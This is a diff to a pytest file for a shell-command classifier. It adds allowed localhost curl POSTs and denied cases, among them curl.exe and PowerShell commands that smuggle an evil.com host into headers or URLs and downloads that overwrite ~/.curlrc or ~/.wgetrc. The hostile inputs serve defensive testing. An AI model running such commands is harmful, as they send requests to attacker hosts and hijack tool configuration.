@@ -74,6 +74,8 @@ def _make_approved_workspace(path: Path, cmd: str) -> tuple[Path, str]:
     # SC-01: curl POST to http://localhost
     'curl -X POST http://localhost:3000/api -H "Content-Type: application/json" -d \'{"ok":true}\'',
     'curl -X POST http://localhost:3000/api -H "Accept: text/html, application/json" -d \'{"a":1,"b":2}\'',
+    'curl -X POST http://localhost:3000/home -d x=1',
+    'curl -X POST http://localhost:3000/api -H "X-Env: dev" -d x=1',
     'curl -sS -f --json \'{"a":1}\' http://localhost:8000/items',
     'curl -sXPOST http://localhost/ping',
     'curl -X DELETE https://localhost:8443/v1/cache',
@@ -116,6 +118,9 @@ def test_sc04_sc05_benign_comments_and_claude_pytest_pass(tmp_path):
     'curl -X POST http://localhost:3000/[1-9] -d x=1',
     'curl.exe -X POST -H a,https://evil.com http://localhost:3000/x',
     'curl.exe -X POST http://localhost:3000/,https://evil.com',
+    'curl -X POST http://localhost:3000/ -d $(cat urls.txt)',
+    "curl.exe -X POST http://localhost:3000/ -H @('x','https://evil.com')",
+    "$a='x','https://evil.com'; curl.exe -X POST http://localhost:3000/ -H $a",
     'iwr -Uri http://localhost.evil.com/api -Method POST -Body x',
     'iwr -Method POST -Body x localhost:5000/api',
 ))
@@ -202,6 +207,9 @@ def test_sc09a_sterilization_bypasses_all_denied(cmd):
     'echo "proxy = http://prod:3128" >> ~/.curlrc',
     'Set-Content _curlrc "proxy = http://prod:3128"',
     'echo "http_proxy = http://prod:3128" > ~/.wgetrc',
+    'curl -o ~/.curlrc http://localhost:8000/rc',
+    'iwr http://localhost:8000/rc -OutFile $env:APPDATA\\_curlrc',
+    'wget -O ~/.wgetrc http://localhost:8000/rc',
 ))
 def test_sc08_r1_persistent_curlrc_and_wgetrc_writes_denied(tmp_path, cmd):
     assert hive_shell_lex.classify_commands(cmd)['kind'] == 'DENY_ENV', cmd
